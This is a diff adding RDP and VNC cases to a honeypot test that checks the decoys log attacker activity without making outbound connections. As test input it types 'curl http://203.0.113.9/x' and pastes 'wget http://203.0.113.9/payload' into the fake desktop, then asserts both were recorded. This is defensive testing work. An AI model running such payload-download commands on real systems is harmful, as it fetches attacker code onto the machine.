@@ -163,6 +163,8 @@ async def test_remote_and_dns_honeypots_make_no_outbound_connections(
                     "listen": loopback,
                     "settings": {"credentials": [{"username": "*"}]},
                 },
+                {"plugin": "rdp", "listen": loopback},
+                {"plugin": "vnc", "listen": loopback, "settings": {"authentication": "none"}},
             ]
         },
         base_dir=tmp_path,
@@ -283,6 +285,35 @@ async def test_remote_and_dns_honeypots_make_no_outbound_connections(
 
         await asyncio.to_thread(smb_session)
 
+        # RDP: a load balancer's routing token, which names a server at 203.0.113.9.
+        rdp_reader, rdp_writer = await asyncio.open_connection("127.0.0.1", ports["rdp"]["tcp"])
+        request = b"Cookie: msts=158400715.15629.0000\r\n"
+        rdp_writer.write(b"\x03\x00" + (11 + len(request)).to_bytes(2, "big"))
+        rdp_writer.write(bytes([6 + len(request), 0xE0, 0, 0, 0, 0, 0]) + request)
+        await rdp_writer.drain()
+        assert (await asyncio.wait_for(rdp_reader.readexactly(11), 5))[5] == 0xD0
+        rdp_writer.close()
+        await rdp_writer.wait_closed()
+
+        # VNC: a command typed into the desktop and a URL pasted to it.
+        vnc_reader, vnc_writer = await asyncio.open_connection("127.0.0.1", ports["vnc"]["tcp"])
+        await asyncio.wait_for(vnc_reader.readexactly(12), 5)
+        vnc_writer.write(b"RFB 003.008\n")
+        assert await asyncio.wait_for(vnc_reader.readexactly(2), 5) == b"\x01\x01"
+        vnc_writer.write(b"\x01")
+        assert await asyncio.wait_for(vnc_reader.readexactly(4), 5) == bytes(4)
+        vnc_writer.write(b"\x01")
+        server_init = await asyncio.wait_for(vnc_reader.readexactly(24), 5)
+        await asyncio.wait_for(vnc_reader.readexactly(int.from_bytes(server_init[20:], "big")), 5)
+        for character in "curl http://203.0.113.9/x\r":
+            keysym = 0xFF0D if character == "\r" else ord(character)
+            vnc_writer.write(bytes([4, 1, 0, 0]) + keysym.to_bytes(4, "big"))
+        url = b"wget http://203.0.113.9/payload"
+        vnc_writer.write(bytes([6, 0, 0, 0]) + len(url).to_bytes(4, "big") + url)
+        await vnc_writer.drain()
+        vnc_writer.close()
+        await vnc_writer.wait_closed()
+
         # DNS: recursive queries for names outside the served zones.
         for name in (b"\x08attacker\x07example\x00", b"\x03www\x06google\x03com\x00"):
             query = b"\x12\x34\x01\x00\x00\x01\x00\x00\x00\x00\x00\x00" + name + b"\x00\x01\x00\x01"
@@ -306,3 +337,6 @@ async def test_remote_and_dns_honeypots_make_no_outbound_connections(
     assert guard.lookups == []
     assert guard.connects == []
     assert len(sink.of_type(EventType.QUERY_RECEIVED)) == 4
+    commands = {event.data["command"] for event in sink.of_type(EventType.COMMAND_EXECUTED)}
+    assert 'CONNECT protocols=RDP (no negotiation) cookie="msts=158400715.15629.0000"' in commands
+    assert {"curl http://203.0.113.9/x", "wget http://203.0.113.9/payload"} <= commands
